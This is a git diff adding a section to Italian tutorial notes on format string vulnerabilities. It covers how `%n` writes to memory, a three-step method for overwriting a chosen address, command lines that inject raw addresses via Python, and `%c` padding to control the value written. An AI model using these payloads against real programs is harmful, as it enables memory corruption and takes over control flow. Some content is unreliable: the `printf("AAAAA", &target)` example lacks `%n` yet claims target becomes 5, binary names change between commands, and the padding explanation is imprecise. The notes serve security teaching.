@@ -171,6 +171,57 @@ Nelle righe 146-147, troviamo il flag:
 Possiamo usare questa tecnica per fare information leakage e cercare informazioni rilevanti in memoria.
 
 ## Scrivere sullo stack
+Consideriamo ora il segnaposto `%n`: 
+> scrive, all'indirizzo fornito com argomento, il numero di caratteri stampati dalla `printf`. Il numero di caratteri **è quello stampato**, non quello della format string
+```
+int target;
+printf("AAAAA", &target);
+//target == 5
+```
+
+Torniamo al codice sopra: se lanciamo di nuovo l'esecuzione dandogli come argomento una forma string contenente `%n`;
+```
+$ ./vuln.o "AAAA %x %x %x"
+AAAA F7FA4E34 0 F7D98CB9h
+
+$ ./vuln.c.o "AAAA %x %n %x"
+Segmentation fault (core dumped)
+```
+L'idea non è a caso: con `%n` è stata tentata la scrittura di un valore (il numero di caratteri stampati) all'indirizzo 0 (il valore letto dallo stack e interpretato dal segnaposto `%n`).
+
+Come exploitare questo comportamento?
+1. mettere sullo stack l'indirizzo della cella target da modificare
+2. usare `%x` e `%N$x` per trovare **dove si trova** questo indirizzo
+3. usare `%n` in quella posizione (dell'indirizzo) per caricare un valore nella cella target
+
+### Domanda 1: in pratica, come scrivere un indirizzo sullo stack usando solo una format string? Fin'ora l'unica cosa che abbiamo scritto è AAAA
+Per facilitarci, useremo Python per generare caratteri non printabili
+```
+$ ./vuln "`python3 -c 'print("AAAA %3$n ")'`"
+# In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo $comando1 "argomento output comando2"
+```
+
+> Sintassi comando `python3 -c 'print("AAAA %3$n ")'`
+> - -c : esegue direttamente l'istruzione (senza sorgente)
+> - print() : stampa caratteri
+
+Quindi, per stampare lo specifico indirizzo target (ad esempio):
+```
+$ ./vuln "`python3 -c 'print("\xcc\xf6\xff\xbf%3$n ")'`"
+```
+### Domanda 2: con %n possiamo scrivere solo il numero di caratteri che abbiamo stampato fin'ora. Come possiamo quindi stampare un numero arbitrario a nostra scelta?
+Useremo il segnaposto `%c` e la _minimum field width_: in pratica con il comando:
+```
+printf("|%050c|\n", 0x44);
+```
+otteniamo la stringa `|0000000000000000000000000000000000000000000000000D|`
+> Sintassi format string `"%050c"`:
+> - % : inizio della specifica
+> - 0 : flag usato per il padding (in questo caso mette 50 0. Potrebbe anche essere un semplice spazio)
+> - 50 : il numero di flag (la cosiddetta _field width_, larghezza di campo)
+> - c: carattere di conversione, il terminatore del padding. In questo caso è 0x44, cioè D in hex.
+
+
 
 ## Contromisure
 
